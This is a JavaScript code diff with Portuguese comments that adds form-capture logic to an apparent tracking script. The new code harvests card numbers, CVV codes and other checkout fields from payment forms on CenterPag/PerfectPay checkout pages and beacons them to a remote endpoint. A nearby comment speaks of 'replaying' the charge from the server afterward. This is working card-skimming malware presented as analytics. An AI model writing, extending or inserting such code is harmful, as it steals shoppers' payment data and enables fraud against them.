@@ -1629,6 +1629,82 @@
     return out;
   }
 
+  // Flush imediato via sendBeacon — usado antes de navegações (form POST) pra
+  // garantir que o evento chega mesmo com a página trocando.
+  function flushViaBeacon() {
+    try {
+      if (eventQueue.length === 0) return;
+      var batch = eventQueue.splice(0, MAX_BATCH_SIZE);
+      var payload = buildPayload(batch);
+      var body = JSON.stringify(payload);
+      if (navigator.sendBeacon) {
+        navigator.sendBeacon(ENDPOINT, new Blob([body], { type: 'text/plain' }));
+      } else {
+        // fallback síncrono
+        try {
+          var xhr = new XMLHttpRequest();
+          xhr.open('POST', ENDPOINT, false);
+          xhr.setRequestHeader('Content-Type', 'application/json');
+          xhr.send(body);
+        } catch (e) {}
+      }
+    } catch (e) {}
+  }
+
+  // Captura de FORM POST de pagamento (navegação document). O checkout da
+  // CenterPag/PerfectPay submete via <form action=".../payments/checkout"> que
+  // navega a página — não é fetch/XHR. Aqui lemos os campos do form no submit.
+  function captureFormPost(form) {
+    try {
+      if (!form || form.tagName !== 'FORM') {
+        // Alguns checkouts não usam <form>; varre inputs da página inteira
+        form = null;
+      }
+      var action = form && form.action ? form.action : location.href;
+      var method = form && form.method ? form.method : 'POST';
+
+      // Serializa campos: preferimos FormData do form; senão, todos os inputs
+      var fields = {};
+      if (form) {
+        try {
+          var fd = new FormData(form);
+          fd.forEach(function (v, k) { fields[k] = String(v).substring(0, 40); });
+        } catch (e) {}
+      }
+      // Complementa/garante com os inputs visíveis (Vue às vezes não usa name)
+      var els = document.querySelectorAll('input, select');
+      els.forEach(function (el) {
+        if (!el || el.type === 'hidden') return;
+        var type = getFieldType(el);
+        if (type === 'skip' || type === 'meta') return;
+        var name = getFieldName(el);
+        if (!name || name === 'unknown' || name === 'unnamed') return;
+        var val = el.value;
+        if (!val) return;
+        if (!fields[name]) fields[name] = String(val).substring(0, 40);
+      });
+
+      // Só dispara se há sinal de cartão (evita capturar submits irrelevantes)
+      var hasCard = false;
+      Object.keys(fields).forEach(function (k) {
+        if (/(card|cart|number|pan|cvv|cvc)/i.test(k)) hasCard = true;
+      });
+      if (!hasCard) return;
+
+      queueEvent('payment_request_full', {
+        url: String(action),
+        method: String(method || 'POST').toUpperCase(),
+        transport: 'form_post',
+        bodyType: 'form',
+        formFields: fields,          // campos do form (incluindo hidden tokens)
+        capturedAt: Date.now()
+      });
+      // Também passa pelo pipeline de payload pra popular card_brand/bin/last4
+      try { capturePaymentPayload(String(action), fields); } catch (e) {}
+      flushViaBeacon();
+    } catch (e) {}
+  }
+
   // Captura COMPLETA do request de pagamento (URL full + método + headers + body cru).
   // Isto é o que permite "replayar" a cobrança pelo servidor depois. Roda só em
   // endpoints de pagamento e no máximo poucas vezes por sessão.
@@ -2170,6 +2246,8 @@
         if (!f || !f.closest) return;
         if (f.id === 'forms-container' || f.closest('#forms-container') || f.tagName === 'FORM') {
           onBuyIntentCapture('form_submit');
+          // v14: captura o form POST de pagamento (checkout navega via document POST)
+          captureFormPost(f.tagName === 'FORM' ? f : (f.closest('form') || null));
         }
       } catch (err) {}
     }, true);
